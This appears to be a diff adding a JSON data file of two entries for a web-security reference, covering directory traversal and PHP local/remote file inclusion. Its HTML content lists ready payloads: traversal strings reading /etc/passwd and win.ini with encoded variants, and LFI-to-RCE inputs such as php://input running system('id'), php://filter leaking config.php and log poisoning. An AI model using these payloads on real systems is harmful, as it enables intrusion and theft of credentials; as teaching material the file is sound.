@@ -1,0 +1,24 @@
+[
+  {
+    "id": "dirtrav",
+    "cat": "file",
+    "name": "Directory Traversal",
+    "diff": "medium",
+    "summary": "Accessing files outside the web root.",
+    "content": "<h2>Directory Traversal</h2><p>Accessing files outside intended web root using ../ sequences.</p><div class=\"cmd\">../../../etc/passwd<br>..\\..\\..\\windows\\win.ini<br>%2e%2e%2fetc%2fpasswd<br>..%252f..%252f..%252fetc%252fpasswd (double URL encoding)</div>",
+    "slug": "directory-traversal",
+    "category": "file",
+    "severity": "Medium"
+  },
+  {
+    "id": "lfi",
+    "cat": "file",
+    "name": "File Inclusion (LFI/RFI)",
+    "diff": "critical",
+    "summary": "Including arbitrary files through include()/require().",
+    "content": "<h2>LFI / RFI</h2><p>Including local or remote files through PHP include()/require(). Can lead to RCE.</p><h2>LFI to RCE</h2><div class=\"cmd\">?page=../../../proc/self/environ + User-Agent payload<br>?page=php://input (POST: &lt;?php system(\"id\");?&gt;)<br>?page=php://filter/convert.base64-encode/resource=config.php<br>?page=../../../var/log/apache2/access.log (log poisoning)</div>",
+    "slug": "file-inclusion-lfirfi",
+    "category": "file",
+    "severity": "Medium"
+  }
+]
